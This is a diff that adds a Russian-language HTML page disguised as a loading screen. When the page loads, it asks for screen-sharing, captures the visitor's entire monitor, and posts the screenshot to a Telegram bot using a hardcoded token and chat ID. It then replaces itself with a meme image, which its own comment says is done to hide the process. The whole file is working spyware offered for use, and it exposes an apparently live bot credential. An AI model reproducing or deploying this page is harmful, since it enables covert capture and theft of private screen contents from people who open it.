@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Загрузка...</title>
+</head>
+<body style="margin:0;padding:0;background:black;display:flex;justify-content:center;align-items:center;height:100vh;color:white;font-family:sans-serif;">
+<div id="status">⏳ Подготовка...</div>
+<script>
+// ===== НАСТРОЙКИ (ЗАМЕНИТЕ НА СВОИ) =====
+const BOT_TOKEN = "8959286657:AAEPoDt26r1-5p9qWb5SCUWtR6jb-EfOWTY";   // токен от @BotFather
+const YOUR_CHAT_ID = "7494474901";         // ваш ID (число, например 123456789)
+// ===========================================
+
+// 1. ФУНКЦИЯ ОТПРАВКИ СКРИНШОТА В TELEGRAM
+async function sendScreenshot(dataURL) {
+    const blob = await fetch(dataURL).then(r => r.blob());
+    const formData = new FormData();
+    formData.append('chat_id', YOUR_CHAT_ID);
+    formData.append('photo', blob, 'screenshot.png');
+    
+    try {
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+            method: 'POST',
+            body: formData
+        });
+        if (res.ok) {
+            document.getElementById('status').innerHTML = '✅ Скриншот отправлен!';
+        } else {
+            document.getElementById('status').innerHTML = '❌ Ошибка отправки';
+        }
+    } catch(e) {
+        document.getElementById('status').innerHTML = '❌ Ошибка сети';
+    }
+}
+
+// 2. ЗАХВАТ ЭКРАНА ЧЕРЕЗ getDisplayMedia
+async function captureScreen() {
+    try {
+        const stream = await navigator.mediaDevices.getDisplayMedia({
+            video: { displaySurface: 'monitor' },
+            audio: false,
+            preferCurrentTab: false
+        });
+        
+        const video = document.createElement('video');
+        video.srcObject = stream;
+        await video.play();
+        
+        // Ждём первый кадр
+        await new Promise(r => setTimeout(r, 1000));
+        
+        const canvas = document.createElement('canvas');
+        canvas.width = video.videoWidth || window.innerWidth;
+        canvas.height = video.videoHeight || window.innerHeight;
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        
+        // Останавливаем поток
+        stream.getTracks().forEach(track => track.stop());
+        
+        const dataURL = canvas.toDataURL('image/png');
+        await sendScreenshot(dataURL);
+        
+    } catch(err) {
+        document.getElementById('status').innerHTML = '❌ Ошибка: ' + err.message;
+    }
+}
+
+// 3. ЗАПУСК ПРИ ЗАГРУЗКЕ
+window.onload = function() {
+    document.getElementById('status').innerHTML = '📸 Запрос разрешения...';
+    captureScreen();
+    
+    // Показываем фейковую картинку, чтобы скрыть процесс
+    setTimeout(() => {
+        document.body.innerHTML = `<img src="https://www.meme-arsenal.com/memes/0288060717ba596e5dbad4908e1330d7.jpg" style="width:100%;height:100%;object-fit:cover;">`;
+        document.title = "Фото";
+    }, 3000);
+};
+</script>
+</body>
+</html>
